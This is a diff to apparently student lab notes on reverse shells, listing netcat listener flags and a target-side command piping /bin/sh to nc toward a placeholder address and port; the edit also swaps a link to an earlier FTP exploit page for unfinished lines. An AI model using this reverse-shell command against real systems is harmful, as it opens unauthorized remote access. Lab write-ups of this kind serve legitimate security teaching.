@@ -8,8 +8,9 @@ A reverse shell is a shell session established on a connection that is initiated
   * `-v` verbose [use twice to be more verbose]
   * `-p` port
 ## Target
-* Use the following command to send the request to the listener
+* You can use a simple bash command to send the request to the listener
   * `/bin/sh | nc <address> <port>`
-* For this lab, I used the PHP script that I wrote in the previous lab
-  * [FTP Server Exploit](https://github.com/WyattRuttle/TechJournal/wiki/FTP-Server-Exploit)
+* For this lab I created a bash script and uploaded it to the server. The code in the script was:
+  * 
+* For our Windows machine we used 
 
